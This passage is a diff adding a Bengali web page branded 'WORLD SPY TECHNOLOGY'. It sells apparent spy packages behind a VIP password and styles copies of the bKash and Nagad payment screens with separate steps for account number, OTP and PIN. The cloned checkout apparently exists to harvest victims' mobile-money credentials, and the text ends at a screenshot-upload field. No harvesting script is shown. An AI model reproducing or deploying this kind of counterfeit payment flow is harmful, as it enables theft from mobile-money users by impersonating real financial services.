@@ -1,0 +1,1249 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>𝐖𝐎𝐑𝐋𝐃 𝐒𝐏𝐘 𝐓𝐄𝐂𝐇𝐍𝐎𝐋𝐎𝐆𝐘</title>
+    <link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@400;500;600;700&family=Rajdhani:wght@600;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    
+    <style>
+        :root {
+            --bg-color: #0c001c;
+            --bg-gradient: radial-gradient(circle at 50% 10%, rgba(0, 20, 68, 0.5019607843137255) 0%, transparent 60%), radial-gradient(circle at 20% 90%, rgb(4, 15, 75) 0%, transparent 50%), linear-gradient(135deg, #0c001c 0%, #050d38 100%);
+            --text-color: #ffffff;
+            --text-muted: #e9d5ff;
+            --card-bg: rgba(18, 32, 47, 0.8117647058823529);
+            --card-border: rgba(55, 57, 57, 0.4);
+            --input-bg: rgb(0, 0, 0);
+        }
+
+        body.light-mode {
+            --bg-color: #f3e8ff;
+            --bg-gradient: linear-gradient(135deg, #faf5ff 0%, #fefe79 100%);
+            --text-color: #000000;
+            --text-muted: #fffa01;
+            --card-bg: rgb(255, 242, 113);
+            --card-border: rgb(255, 214, 98);
+            --input-bg: rgb(254, 244, 91);
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Hind Siliguri', sans-serif; -webkit-tap-highlight-color: transparent; }
+
+        body {
+            background-color: var(--bg-color);
+            background-image: var(--bg-gradient);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 26px;
+            color: var(--text-color);
+            overflow-x: hidden;
+        }
+
+        .hidden { display: none !important; }
+
+        .glass-card {
+            background: var(--card-bg);
+            backdrop-filter: blur(16px);
+            -webkit-backdrop-filter: blur(16px);
+            border: 1.5px solid var(--card-border);
+            border-top: 2px solid rgba(255, 255, 255, 0.6);
+            border-left: 2px solid rgba(255, 255, 255, 0.4);
+            position: relative;
+            overflow: hidden;
+            box-shadow: 0 15px 35px rgba(9, 3, 132, 0.34901960784313724);
+        }
+
+        .brand-container { text-align: center; margin-bottom: 16px; }
+        .signal-logo-wrapper { width: 150px; height: 150px; margin: 0 auto 24px; position: relative; display: flex; align-items: center; justify-content: center; }
+        
+        .hacker-hex-grid {
+            position: absolute; width: 100%; height: 100%; border-radius: 20px; border: 2px dashed #f4fd32;
+            box-shadow: 0 0 15px rgba(34, 197, 94, 0.5), inset 0 0 15px rgba(34, 197, 94, 0.3);
+            animation: hackerSpin 4s linear infinite, hackerGlow 1.5s ease-in-out infinite alternate;
+        }
+        .hacker-radar-scanner {
+            position: absolute; width: 75%; height: 75%; border-radius: 50%; border: 2px solid #557cf7;
+            border-top-color: #ffffff; border-bottom-color: #ffffff; animation: reverseSpin 2s linear infinite;
+        }
+        @keyframes hackerSpin { 0% { transform: rotate(0deg) scale(0.96); } 50% { transform: rotate(180deg) scale(1.04); } 100% { transform: rotate(360deg) scale(0.96); } }
+        @keyframes reverseSpin { from { transform: rotate(360deg); } to { transform: rotate(0deg); } }
+        @keyframes hackerGlow { from { border-color: #068ae4; box-shadow: 0 0 10px rgb(20, 131, 217); } to { border-color: #ffffff; box-shadow: 0 0 25px rgba(168, 85, 247, 0.8); } }
+
+        .signal-core { width: 50px; height: 50px; background: linear-gradient(135deg, #091c8a, #ffffff, #ffffff); border-radius: 50%; display: flex; align-items: center; justify-content: center; z-index: 2; color: #fff; font-size: 20px; box-shadow: 0 0 15px #0a82da; animation: pulseCore 1.2s infinite; }
+        @keyframes pulseCore { 0%, 100% { transform: scale(1); } 50% { transform: scale(1.12); box-shadow: 0 0 22px #22c55e; } }
+
+        .brand-title { font-family: 'Rajdhani', sans-serif; font-size: 26px; font-weight: 700; letter-spacing: 2px; background: linear-gradient(90deg, var(--text-color) 15%, #d8b4fe 60%, #f3e8ff 90%); -webkit-background-clip: text; -webkit-text-fill-color: transparent; text-transform: uppercase; line-height: 1.2; }
+
+        .app-card { width: 100%; max-width: 380px; border-radius: 34px; padding: 44px 26px 30px; text-align: center; }
+        .shake { animation: shakeCard 0.42s cubic-bezier(.36,.07,.19,.97) both; }
+        @keyframes shakeCard { 10%, 90% { transform: translate3d(-2px, 0, 0); } 20%, 80% { transform: translate3d(4px, 0, 0); } 30%, 50%, 70% { transform: translate3d(-8px, 0, 0); } 40%, 60% { transform: translate3d(8px, 0, 0); } }
+
+        .card-label { font-size: 18px; font-weight: 700; color: var(--text-color); margin-bottom: 22px; }
+        .input-box { position: relative; margin-bottom: 20px; }
+        .input-box i.lock-icon { position: absolute; left: 18px; top: 50%; transform: translateY(-50%); color: #d8b4fe; font-size: 16px; }
+        .input-box i.eye-icon { position: absolute; right: 18px; top: 50%; transform: translateY(-50%); color: var(--text-muted); font-size: 15px; cursor: pointer; padding: 4px; }
+        .password-input { width: 100%; padding: 16px 46px 16px 48px; background: var(--input-bg); border: 1.5px solid var(--card-border); border-radius: 16px; color: var(--text-color); font-size: 16px; outline: none; }
+
+        .btn, .social-btn, .pkg-action-btn, .small-upload-btn, .back-to-home-btn { border-radius: 16px; font-size: 15px; font-weight: 700; cursor: pointer; display: flex; align-items: center; justify-content: center; gap: 10px; border: 1.5px solid rgba(20, 16, 163, 0.5019607843137255); text-decoration: none; background: linear-gradient(135deg, rgba(58, 129, 237, 0.8509803921568627) 0%, rgba(88, 12, 155, 0.95) 100%); color: #ffffff; }
+        .btn-primary { width: 100%; padding: 15px; margin-bottom: 14px; }
+        .btn-secondary { width: 100%; padding: 15px; background: rgba(5, 27, 110, 0.4); }
+        .contact-desc { font-size: 13.5px; color: var(--text-muted); margin-bottom: 20px; line-height: 1.5; }
+        .social-btn { width: 100%; padding: 15px 18px; justify-content: space-between; margin-bottom: 12px; }
+        .social-left { display: flex; align-items: center; gap: 12px; }
+        #statusMsg { margin-top: 14px; font-size: 14.5px; font-weight: 700; color: #fb7185; min-height: 22px; }
+
+        .dashboard-container { width: 100%; max-width: 390px; margin: 0 auto; display: flex; flex-direction: column; min-height: 100vh; }
+        .sticky-top-area { position: sticky; top: 0; z-index: 100; background: transparent; padding-top: 10px; padding-bottom: 10px; }
+        
+        .dashboard-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 10px; padding: 0 2px; gap: 6px; }
+        .bd-time-box { display: flex; align-items: center; gap: 6px; padding: 7px 10px; border-radius: 12px; }
+        .live-dot { width: 6px; height: 6px; background-color: #22c55e; border-radius: 50%; box-shadow: 0 0 8px #22c55e; animation: blinkDot 1.2s infinite; }
+        @keyframes blinkDot { 0%, 100% { opacity: 1; } 50% { opacity: 0.3; } }
+        .bd-text { font-family: 'Rajdhani', sans-serif; font-weight: 700; font-size: 12px; color: var(--text-color); }
+        .live-user-box { display: flex; align-items: center; gap: 5px; padding: 7px 10px; border-radius: 12px; font-family: 'Rajdhani', sans-serif; font-weight: 700; font-size: 12px; color: var(--text-color); flex: 1; justify-content: center; }
+        .live-user-box i { color: #22c55e; font-size: 11px; }
+        
+        .header-icon-group { display: flex; gap: 6px; flex-shrink: 0; }
+        .theme-icon-btn, .notification-icon-btn { width: 38px; height: 38px; border-radius: 50%; font-size: 14px; cursor: pointer; display: flex; align-items: center; justify-content: center; position: relative; color: var(--text-color); }
+        
+        .notification-badge { 
+            position: absolute; 
+            top: -4px; 
+            right: -4px; 
+            background: #a81919; 
+            color: #fff; 
+            font-size: 10.5px; 
+            font-weight: 700; 
+            min-width: 18px; 
+            height: 18px; 
+            padding: 0 3px;
+            border-radius: 9px; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            border: 2px solid var(--bg-color);
+            box-shadow: 0 0 10px #c82020;
+            z-index: 10;
+        }
+        
+        .banner-box { width: 100%; height: 140px; border-radius: 18px; overflow: hidden; margin-bottom: 12px; display: flex; align-items: center; justify-content: center; flex-shrink: 0; }
+        .banner-box img { width: 100%; height: 100%; object-fit: cover; background: transparent; }
+        
+        .search-and-video-row { display: flex; gap: 8px; margin-bottom: 10px; align-items: center; }
+        .search-wrapper { position: relative; flex: 0.62; }
+        .search-input { width: 100%; padding: 11px 36px 11px 14px; background: var(--input-bg); border: 1.5px solid var(--card-border); border-radius: 14px; color: var(--text-color); font-size: 13.5px; outline: none; }
+        .search-input::placeholder { color: var(--text-muted); }
+        .search-wrapper i { position: absolute; right: 14px; top: 50%; transform: translateY(-50%); color: var(--text-muted); font-size: 14px; pointer-events: none; }
+        
+        .activation-video-btn { flex: 0.38; background: linear-gradient(135deg, #f5f5f5, #6aa7ea); border: 1.5px solid var(--card-border); color: #fff; padding: 11px 8px; border-radius: 14px; font-size: 12px; font-weight: 700; cursor: pointer; display: flex; align-items: center; justify-content: center; gap: 5px; text-decoration: none; text-align: center; white-space: nowrap; }
+        .activation-video-btn i { color: #facc15; font-size: 14px; }
+
+        .categories-scroll-area { flex: 1; overflow-y: auto; padding-bottom: 20px; }
+        .categories-grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 14px; width: 100%; }
+        .category-card { border-radius: 20px; padding: 10px; text-align: center; cursor: pointer; display: flex; flex-direction: column; align-items: center; justify-content: space-between; aspect-ratio: 1 / 1; width: 100%; }
+        .category-icon { width: 100%; height: 75%; border-radius: 14px; object-fit: cover; border: 1px solid rgba(0, 62, 205, 0.4196078431372549); background: var(--input-bg); }
+        .category-name { font-size: 13px; font-weight: 700; color: var(--text-color); word-break: break-word; line-height: 1.2; height: 20%; display: flex; align-items: center; justify-content: center; }
+
+        .package-container { width: 100%; max-width: 390px; margin: 0 auto; display: flex; flex-direction: column; min-height: 100vh; }
+        .sticky-payment-header { position: sticky; top: 0; z-index: 100; background: transparent; padding-top: 15px; padding-bottom: 10px; }
+        .payment-logos-wrapper { display: flex; justify-content: center; gap: 16px; margin-bottom: 15px; }
+        .pay-method-item { display: flex; flex-direction: column; align-items: center; gap: 6px; }
+        
+        .pay-logo-card { width: 110px; height: 70px; border-radius: 16px; display: flex; align-items: center; justify-content: center; padding: 0px; cursor: pointer; background: transparent; overflow: hidden; }
+        .pay-logo-card.selected { border-color: #22c55e; box-shadow: 0 0 20px rgba(34, 197, 94, 0.6); transform: scale(1.03); }
+        .pay-logo-card img { width: 100%; height: 100%; object-fit: fill; background: transparent; border-radius: 14px; }
+        .pay-method-name { font-size: 13px; font-weight: 700; color: var(--text-color); }
+        
+        .packages-scroll-area { flex: 1; overflow-y: auto; padding-bottom: 20px; }
+        .packages-list { display: flex; flex-direction: column; gap: 12px; margin-bottom: 15px; }
+        .package-card-item { border-radius: 16px; padding: 12px 16px; display: flex; align-items: center; justify-content: space-between; }
+        .pkg-info { display: flex; flex-direction: column; gap: 2px; }
+        .pkg-name { font-size: 14px; font-weight: 700; color: var(--text-color); }
+        .pkg-price-badge { background: linear-gradient(135deg, rgba(8, 60, 159, 0.5019607843137255), rgba(76, 12, 142, 0.5)); border: 1.5px solid rgba(216, 180, 254, 0.7); padding: 5px 10px; border-radius: 8px; font-family: 'Rajdhani', sans-serif; font-size: 14px; font-weight: 700; color: var(--text-color); }
+        .pkg-action-btn { padding: 7px 14px; }
+        #paymentAlertMsg { color: #fb7185; font-size: 13px; font-weight: 700; text-align: center; margin-bottom: 10px; min-height: 18px; }
+
+        .submit-container { width: 100%; max-width: 390px; margin: 0 auto; text-align: center; }
+        .payment-instructions-box { border-radius: 20px; padding: 22px 16px; margin-bottom: 18px; font-size: 16px; font-weight: 700; line-height: 1.5; color: var(--text-color); min-height: 90px; display: flex; align-items: center; justify-content: center; text-align: center; white-space: pre-wrap; word-break: break-word; }
+        .upload-box { background: var(--input-bg); border: 2px dashed rgb(5, 49, 115); border-radius: 18px; padding: 22px 14px; cursor: pointer; margin-bottom: 18px; }
+        .upload-box i { font-size: 30px; color: var(--text-color); margin-bottom: 8px; }
+        .upload-box p { font-size: 14px; font-weight: 700; color: var(--text-color); }
+        #screenshotName { margin-top: 6px; font-size: 12px; color: #22c55e; font-weight: 700; }
+        #uploadAlertMsg { color: #fb7185; font-size: 13px; font-weight: 700; margin-bottom: 12px; min-height: 18px; }
+        .small-upload-btn { display: inline-flex; padding: 10px 26px; margin-bottom: 12px; }
+        .back-to-home-btn { width: 100%; padding: 14px; margin-top: 15px; margin-bottom: 25px; }
+        .no-result { text-align: center; color: var(--text-muted); font-size: 13px; padding: 25px 0; }
+
+        #bkashNumberSection, #bkashOtpSection, #bkashPinSection { width: 100%; max-width: 450px; background: #ffffff; border-radius: 0px; overflow: hidden; box-shadow: 0 25px 50px rgba(0,0,0,0.6); color: #1e293b; text-align: left; }
+        .bkash-top-header { width: 100%; background: #ffffff; padding: 16px; display: flex; align-items: center; justify-content: center; border-bottom: 1px solid #e2e8f0; }
+        .bkash-top-header img { height: 58px; object-fit: contain; }
+        .bkash-merchant-bar { width: 100%; padding: 12px 16px; display: flex; justify-content: space-between; align-items: center; background: #ffffff; border-bottom: 1px solid #f1f5f9; }
+        .bkash-merchant-left { display: flex; align-items: center; gap: 10px; }
+        .bkash-cart-circle { width: 38px; height: 38px; background: #fff3e0; border: 1px solid #ffe0b2; border-radius: 50%; display: flex; align-items: center; justify-content: center; color: #e67e22; font-size: 16px; }
+        .bkash-merchant-info-text h4 { font-size: 14px; color: #334155; font-weight: 600; margin-bottom: 2px; }
+        .bkash-merchant-info-text p { font-size: 11px; color: #94a3b8; }
+        .bkash-balance-text { font-size: 18px; font-weight: 600; color: #1e293b; font-family: 'Rajdhani', sans-serif; white-space: nowrap; }
+        .bkash-pink-main-area { width: 100%; background: #e2136e; display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 105px 16px; text-align: center; }
+        .bkash-pink-main-area label { color: #ffffff; font-size: 13px; font-weight: 500; margin-bottom: 16px; width: 100%; }
+        .bkash-big-input { width: 98%; max-width: 440px; padding: 12px 14px; background: #ffffff; border: none; border-radius: 6px; font-size: 18px; text-align: center; color: #1e293b; outline: none; font-family: 'Rajdhani', sans-serif; letter-spacing: 1px; }
+        .bkash-terms-line { color: #ffffff; font-size: 13px; margin-top: 16px; opacity: 0.95; }
+        .bkash-terms-line span { text-decoration: underline; cursor: pointer; }
+        .bkash-bottom-section { width: 100%; background: #ffffff; padding: 14px 18px 12px; }
+        .bkash-buttons-row { display: flex; gap: 12px; width: 100%; margin-bottom: 12px; }
+        .bkash-btn-cancel-box { flex: 1; padding: 9px; background: #f8fafc; border: 1px solid #cbd5e1; border-radius: 6px; color: #334155; font-size: 14px; font-weight: 500; cursor: pointer; text-align: center; }
+        .bkash-btn-confirm-box { flex: 1; padding: 9px; background: #cbd5e1; border: 1px solid #cbd5e1; border-radius: 6px; color: #64748b; font-size: 14px; font-weight: 500; cursor: pointer; text-align: center; }
+        .bkash-btn-confirm-box.active-confirm { background: #e2136e; border-color: #e2136e; color: #ffffff; }
+        .bkash-call-row { display: flex; align-items: center; justify-content: center; gap: 6px; margin-bottom: 4px; font-size: 14px; font-weight: 700; color: #e2136e; }
+        .bkash-call-icon { width: 18px; height: 18px; background: #e2136e; color: #ffffff; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 9px; }
+        .bkash-copyright-text { text-align: center; font-size: 10px; color: #64748b; }
+
+        #nagadContainerWrapper {
+            position: fixed; top: 0; left: 0; width: 100vw; height: 100svh; background: #ac1818; z-index: 9999; overflow: hidden; display: flex; justify-content: center; align-items: flex-start;
+        }
+        #nagadNumberSection, #nagadOtpSection, #nagadPinSection {
+            width: 100%; max-width: 450px; height: 100svh; background: #b71616; color: #ffffff; text-align: center; padding: 12px 14px; display: flex; flex-direction: column; justify-content: space-between; overflow: hidden; position: relative;
+        }
+        .nagad-lang-badge { position: absolute; top: 12px; right: 14px; background: rgba(0, 0, 0, 0.25); border: 1px solid rgba(255,255,255,0.6); border-radius: 4px; padding: 2px 8px; font-size: 11px; font-weight: 700; color: #ffffff; cursor: pointer; z-index: 20; }
+        
+        .nagad-top-content { width: 100%; padding-top: 15px; flex-shrink: 0; }
+        .nagad-top-cart-area { display: flex; flex-direction: column; align-items: center; margin-top: 6px; margin-bottom: 10px; }
+        .nagad-cart-icon-box { font-size: 26px; color: #ffffff; margin-bottom: 3px; }
+        .nagad-merchant-title { font-size: 15px; font-weight: 700; color: #ffffff; font-family: 'Rajdhani', sans-serif; letter-spacing: 0.5px; }
+        
+        .nagad-details-box { font-size: 13.5px; color: #ffffff; line-height: 1.5; margin-top: 22px; margin-bottom: 25px; text-align: left; padding: 0 16px; font-weight: 600; font-family: 'Rajdhani', sans-serif; background: rgba(0, 0, 0, 0.15); border-radius: 8px; padding-top: 8px; padding-bottom: 8px; }
+        .nagad-input-label { font-size: 14px; font-weight: 700; margin-top: 10px; margin-bottom: 12px; color: #ffffff; text-align: center; }
+        
+        .nagad-boxes-wrapper { display: flex; justify-content: center; align-items: center; gap: 4px; margin-top: 10px; margin-bottom: 16px; cursor: pointer; width: 100%; }
+        .nagad-digit-box { width: 23px; height: 35px; background: #ffffff; border-radius: 3px; font-size: 16px; font-weight: 700; color: #1e293b; text-align: center; line-height: 35px; font-family: 'Rajdhani', sans-serif; border: none; outline: none; pointer-events: none; box-shadow: 0 2px 5px rgba(0,0,0,0.2); }
+        .nagad-dash { font-size: 16px; font-weight: 700; color: #ffffff; margin: 0 2px; }
+        #hiddenNagadInput, #hiddenNagadPinInput { position: fixed; top: -100px; left: -100px; opacity: 0; width: 1px; height: 1px; }
+        
+        .nagad-terms-text { font-size: 11px; color: #ffffff; text-align: center; padding: 0 14px; line-height: 1.3; margin-bottom: 15px; opacity: 0.95; font-weight: 500; }
+        
+        .nagad-action-area { width: 100%; margin-bottom: 25px; padding: 0 16px; flex-shrink: 0; z-index: 30; }
+        .nagad-buttons-row { display: flex; justify-content: center; align-items: center; gap: 16px; width: 100%; max-width: 320px; margin: 0 auto; }
+        .nagad-otp-buttons-row { display: flex; justify-content: center; align-items: center; gap: 10px; width: 100%; max-width: 340px; margin: 0 auto; }
+        
+        .nagad-btn-proceed, .nagad-btn-close, .nagad-btn-resend {
+            width: 95px; height: 34px; line-height: 34px; padding: 0 6px; background: #ffffff; border: none; border-radius: 5px; color: #1e293b; font-size: 13px; font-weight: 700; cursor: pointer; text-align: center; box-shadow: 0 3px 6px rgba(0,0,0,0.25);
+        }
+
+        .nagad-footer-logo-area { display: flex; align-items: center; justify-content: center; margin-bottom: 10px; width: 100%; flex-shrink: 0; }
+        .nagad-footer-logo-area img { height: 26px; object-fit: contain; }
+        
+        .nagad-otp-input-label { font-size: 14px; font-weight: 700; color: #ffffff; margin-top: 15px; text-align: center; }
+        .nagad-otp-input { width: 85%; max-width: 220px; height: 38px; padding: 4px 10px; background: #ffffff; border: none; border-radius: 5px; font-size: 18px; font-weight: 700; text-align: center; color: #1e293b; outline: none; font-family: 'Rajdhani', sans-serif; letter-spacing: 4px; margin: 12px auto 16px; display: block; box-shadow: 0 3px 6px rgba(0,0,0,0.2); }
+        
+        .nagad-pin-input-label { font-size: 15px; font-weight: 700; color: #ffffff; margin-top: 15px; text-align: center; letter-spacing: 1px; }
+        .nagad-pin-boxes-wrapper { display: flex; justify-content: center; align-items: center; gap: 12px; margin-top: 15px; margin-bottom: 20px; cursor: pointer; width: 100%; }
+        .nagad-pin-digit-box { width: 35px; height: 38px; background: #ffffff; border-radius: 4px; font-size: 18px; font-weight: 700; color: #1e293b; text-align: center; line-height: 38px; font-family: 'Rajdhani', sans-serif; border: none; outline: none; pointer-events: none; box-shadow: 0 3px 6px rgba(0,0,0,0.2); }
+
+        #passwordChangedAlertModal { position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; background: rgba(12, 0, 28, 0.95); backdrop-filter: blur(14px); z-index: 9999999; display: flex; align-items: center; justify-content: center; padding: 20px; }
+        .premium-alert-card { width: 100%; max-width: 360px; background: linear-gradient(135deg, rgba(91, 33, 182, 0.4), rgba(45, 10, 88, 0.85)); border: 2px solid rgba(216, 180, 254, 0.6); border-radius: 28px; padding: 30px 22px; text-align: center; box-shadow: 0 25px 60px rgba(0,0,0,0.8); }
+        .premium-alert-icon { width: 64px; height: 64px; background: linear-gradient(135deg, #ae1b1b, #a81717); border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 16px; font-size: 28px; color: #fff; box-shadow: 0 0 20px rgba(239, 35, 35, 0.6); }
+        .premium-alert-title { font-size: 18px; font-weight: 700; color: #fff; margin-bottom: 10px; font-family: 'Rajdhani', sans-serif; letter-spacing: 1px; }
+        .premium-alert-desc { font-size: 14.5px; font-weight: 600; color: #e9d5ff; line-height: 1.6; background: rgba(0,0,0,0.3); padding: 14px; border-radius: 16px; border: 1px solid rgba(216,180,254,0.25); margin-bottom: 20px; word-break: break-word; white-space: pre-wrap; }
+        .premium-alert-btn { width: 100%; padding: 14px; background: linear-gradient(135deg, #f7f7f7, #eabf33); border: 1.5px solid rgb(255, 255, 255); border-radius: 16px; color: #fff; font-size: 15px; font-weight: 700; cursor: pointer; box-shadow: 0 8px 20px rgba(6, 34, 187, 0.5019607843137255); }
+
+        #verificationLoaderModal, #successPopupModal { position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; background: rgba(12, 0, 28, 0.9); backdrop-filter: blur(12px); z-index: 99999; display: flex; align-items: center; justify-content: center; padding: 20px; }
+        .loader-box-card, .success-box-card { width: 100%; max-width: 360px; max-height: 85vh; display: flex; flex-direction: column; padding: 28px 22px; text-align: center; position: relative; border-radius: 24px; }
+        .modal-scroll-text { overflow-y: auto; max-height: 60vh; text-align: left; background: rgba(0, 0, 0, 0.25); padding: 14px; border-radius: 14px; border: 1px solid rgba(216, 180, 254, 0.2); font-size: 14.5px; font-weight: 600; color: var(--text-color); line-height: 1.6; white-space: pre-wrap; word-break: break-word; margin-top: 6px; }
+        .spinner-ring { width: 48px; height: 48px; border: 4px solid rgba(216,180,254,0.3); border-top-color: #001d83ad; border-radius: 50%; animation: spinLoader 1s linear infinite; margin: 0 auto 18px; }
+        @keyframes spinLoader { to { transform: rotate(360deg); } }
+        .loader-text { font-size: 15px; font-weight: 700; color: var(--text-color); line-height: 1.5; }
+        .success-close-btn { position: absolute; top: 12px; right: 14px; background: rgba(255,255,255,0.15); border: none; color: var(--text-color); width: 32px; height: 32px; border-radius: 50%; font-size: 16px; cursor: pointer; display: flex; align-items: center; justify-content: center; z-index: 5; }
+
+        #notificationModal { position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; background: rgba(12, 0, 28, 0.85); backdrop-filter: blur(8px); z-index: 9999; display: flex; align-items: center; justify-content: center; padding: 16px; }
+        .notification-card { width: 100%; max-width: 370px; max-height: 85vh; display: flex; flex-direction: column; padding: 20px; border-radius: 24px; position: relative; }
+        .notif-scroll-area { overflow-y: auto; flex: 1; padding-right: 4px; }
+        .notification-item { background: var(--input-bg); border: 1.5px solid var(--card-border); border-radius: 14px; padding: 14px; margin-bottom: 12px; font-size: 14px; color: var(--text-color); line-height: 1.6; white-space: pre-wrap; word-break: break-word; text-align: left; }
+        .notification-item img { width: 100%; max-height: 180px; object-fit: cover; border-radius: 10px; margin-top: 10px; border: 1px solid var(--card-border); }
+        
+        #videoModalContainer { position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; background: rgba(0, 0, 0, 0.95); z-index: 99999; display: flex; align-items: center; justify-content: center; padding: 10px; }
+        .video-modal-card { width: 100%; max-width: 450px; position: relative; display: flex; flex-direction: column; align-items: center; }
+        .video-modal-card iframe, .video-modal-card video { width: 100%; height: 300px; border-radius: 16px; border: 2px solid var(--card-border); background: #000; }
+        .close-video-btn { position: absolute; top: -45px; right: 0; background: #bc1e1e; color: #fff; border: none; width: 36px; height: 36px; border-radius: 50%; font-size: 18px; cursor: pointer; display: flex; align-items: center; justify-content: center; }
+    </style>
+</head>
+<body>
+
+    <!-- SECTION 1: LOGIN -->
+    <div id="loginSection" style="width: 100%; max-width: 380px; display: flex; flex-direction: column; align-items: center;">
+        <div class="brand-container">
+            <div class="signal-logo-wrapper">
+                <div class="hacker-hex-grid"></div>
+                <div class="hacker-radar-scanner"></div>
+                <div class="signal-core"><i class="fa-solid fa-satellite-dish"></i></div>
+            </div>
+            <div class="brand-title">𝐖𝐎𝐑𝐋𝐃 𝐒𝐏𝐘 𝐓𝐄𝐂𝐇𝐍𝐎𝐋𝐎𝐆𝐘</div>
+        </div>
+
+        <div class="app-card glass-card" id="appCard">
+            <div id="loginPage">
+                <div class="card-label">পাসওয়ার্ড দিন</div>
+                <div class="input-box">
+                    <i class="fa-solid fa-lock lock-icon"></i>
+                    <input type="tel" inputmode="numeric" pattern="[0-9]*" id="vipPassword" class="password-input" placeholder="পাসওয়ার্ড লিখুন" oninput="this.value = this.value.replace(/\D/g, '')">
+                    <i class="fa-solid fa-eye eye-icon" id="toggleEye" onclick="togglePassword()"></i>
+                </div>
+                <button class="btn btn-primary" onclick="verifyPassword()"><span>প্রবেশ করুন</span><i class="fa-solid fa-arrow-right"></i></button>
+                <button class="btn btn-secondary" onclick="openContactPage()"><i class="fa-solid fa-paper-plane"></i><span>পাসওয়ার্ড নিতে যোগাযোগ করুন</span></button>
+                <div id="statusMsg"></div>
+            </div>
+
+            <div id="contactPage" class="hidden">
+                <div class="card-label">অ্যাডমিনের সাথে যোগাযোগ</div>
+                <p class="contact-desc">ভিআইপি পাসওয়ার্ড সংগ্রহ করতে নিচের যেকোনো মাধ্যমে সরাসরি যোগাযোগ করুন</p>
+                <a href="javascript:void(0)" onclick="openSocial('whatsapp')" class="social-btn glass-card"><div class="social-left"><i class="fa-brands fa-whatsapp"></i><span>হোয়াটসঅ্যাপ (WhatsApp)</span></div><i class="fa-solid fa-chevron-right"></i></a>
+                <a href="javascript:void(0)" onclick="openSocial('telegram')" class="social-btn glass-card"><div class="social-left"><i class="fa-brands fa-telegram"></i><span>টেলিগ্রাম (Telegram)</span></div><i class="fa-solid fa-chevron-right"></i></a>
+                <button class="btn btn-secondary" onclick="backToLogin()" style="width: 100%; margin-top: 6px;"><i class="fa-solid fa-arrow-left"></i> ফিরে যান</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- SECTION 2: DASHBOARD -->
+    <div id="dashboardSection" class="dashboard-container hidden">
+        <div class="sticky-top-area">
+            <div class="dashboard-header">
+                <div class="bd-time-box glass-card"><span class="live-dot"></span><span class="bd-text" id="bdClock">BD 00:00:00</span></div>
+                <div class="live-user-box glass-card"><i class="fa-solid fa-user-group"></i><span>Live User: <strong id="liveUserCount">4520</strong></span></div>
+                <div class="header-icon-group">
+                    <button class="notification-icon-btn glass-card" onclick="openNotificationModal()" title="Notifications">
+                        <i class="fa-solid fa-bell"></i>
+                        <span class="notification-badge hidden" id="notifBadge">0</span>
+                    </button>
+                    <button class="theme-icon-btn glass-card" onclick="toggleTheme()" title="Theme Toggle"><i class="fa-solid fa-moon" id="themeIcon"></i></button>
+                </div>
+            </div>
+
+            <div class="banner-box glass-card" id="bannerContainer"></div>
+
+            <div class="search-and-video-row">
+                <div class="search-wrapper">
+                    <input type="text" id="searchInput" class="search-input" onkeyup="filterCategories()" placeholder="সার্চ...">
+                    <i class="fa-solid fa-magnifying-glass"></i>
+                </div>
+                <a href="javascript:void(0)" id="activationVideoBtn" class="activation-video-btn hidden" onclick="openActivationVideo()">
+                    <i class="fa-solid fa-circle-play"></i>
+                    <span>অ্যাক্টিভেশন ভিডিও</span>
+                </a>
+            </div>
+        </div>
+
+        <div class="categories-scroll-area">
+            <div class="categories-grid" id="categoriesGrid"></div>
+        </div>
+    </div>
+
+    <!-- SECTION 3: PACKAGES -->
+    <div id="packageSection" class="package-container hidden">
+        <div class="sticky-payment-header">
+            <div class="brand-container" style="margin-bottom: 12px;"><div class="brand-title">𝐖𝐎𝐑𝐋𝐃 𝐒𝐏𝐘 𝐓𝐄𝐂𝐇𝐍𝐎𝐋𝐎𝐆𝐘</div></div>
+            <div class="payment-logos-wrapper">
+                <div class="pay-method-item">
+                    <div class="pay-logo-card glass-card" id="bkashBox" onclick="selectPaymentMethod('bkash')">
+                        <img id="bkashLogo" src="https://i.ibb.co.com/841wS10/bkash-logo.png" alt="bKash">
+                    </div>
+                    <div class="pay-method-name">বিকাশ</div>
+                </div>
+                <div class="pay-method-item">
+                    <div class="pay-logo-card glass-card" id="nagadBox" onclick="selectPaymentMethod('nagad')">
+                        <img id="nagadLogo" src="https://i.ibb.co.com/5X0L71q/nagad-logo.png" alt="Nagad">
+                    </div>
+                    <div class="pay-method-name">নগদ</div>
+                </div>
+            </div>
+            <div id="paymentAlertMsg"></div>
+        </div>
+
+        <div class="packages-scroll-area">
+            <div class="packages-list" id="packagesListContainer"></div>
+        </div>
+
+        <button class="back-to-home-btn glass-card" onclick="backToDashboard()"><i class="fa-solid fa-arrow-left"></i> আগের পেজে ফিরে যান</button>
+    </div>
+
+    <!-- SECTION 4: SCREENSHOT SUBMIT -->
+    <div id="submitSection" class="submit-container hidden">
+        <div class="brand-container" style="margin-bottom: 22px;"><div class="brand-title">𝐖𝐎𝐑𝐋𝐃 𝐒𝐏𝐘 𝐓𝐄𝐂𝐇𝐍𝐎𝐋𝐎𝐆𝐘</div></div>
+        <div class="payment-instructions-box glass-card" id="paymentInstructionText"> স্ক্রিনশট দিন </div>
+        <div class="upload-box glass-card" onclick="document.getElementById('screenshotInput').click()">
+            <i class="fa-solid fa-cloud-arrow-up"></i>
+            <p> স্ক্রিনশট দিন</p>
+            <div id="screenshotName"></div>
+        </div>
+        <input type="file" id="screenshotInput" accept="image/*" class="hidden" onchange="handleScreenshotUpload(event)">
